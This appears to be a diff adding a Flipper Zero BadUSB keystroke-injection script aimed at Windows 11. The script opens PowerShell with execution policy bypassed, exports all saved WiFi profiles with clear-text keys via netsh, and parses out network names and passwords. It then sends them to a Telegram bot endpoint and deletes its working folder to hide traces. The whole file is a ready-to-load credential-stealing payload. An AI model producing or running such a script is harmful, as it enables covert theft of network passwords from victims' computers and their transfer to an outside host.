@@ -1,0 +1,42 @@
+REM Flipper Zero BadUSB - Win11 WiFi password extract via netsh XML + Telegram
+REM Token & chat already filled. Save as .txt, load on Flipper
+
+DEFAULT_DELAY 45
+
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -NoP -NonI -Ep Bypass
+ENTER
+DELAY 1800
+
+STRING $p="$env:TEMP\p"; ni $p -ItemType Directory -Force | Out-Null; cd $p
+ENTER
+DELAY 600
+
+STRING netsh wlan export profile key=clear | Out-Null
+ENTER
+DELAY 3500
+
+STRING $r = Get-ChildItem *.xml | ForEach-Object { $x = [xml](Get-Content $_.FullName); [PSCustomObject]@{Name=$x.WLANProfile.Name; Password=$x.WLANProfile.MSM.Security.SharedKey.KeyMaterial} }
+ENTER
+DELAY 900
+
+STRING $s = ($r | ForEach-Object { "$($_.Name): $($_.Password)" }) -join [char]10
+ENTER
+DELAY 500
+
+STRING $token = "your_bot_token_here"; $chat = "bot_chat-id"
+ENTER
+DELAY 400
+
+STRING $uri = "https://api.telegram.org/bot$token/sendMessage"
+ENTER
+DELAY 300
+
+STRING for($i=0; $i -lt $s.Length; $i+=3500){ $chunk = $s.Substring($i, [Math]::Min(3500, $s.Length-$i)); Invoke-RestMethod -Uri $uri -Method Post -Body @{chat_id=$chat; text="WiFi Dump:`n$chunk"} -ContentType "application/x-www-form-urlencoded" | Out-Null }
+ENTER
+DELAY 2500
+
+STRING cd ..; Remove-Item $p -Recurse -Force -ErrorAction SilentlyContinue; exit
+ENTER
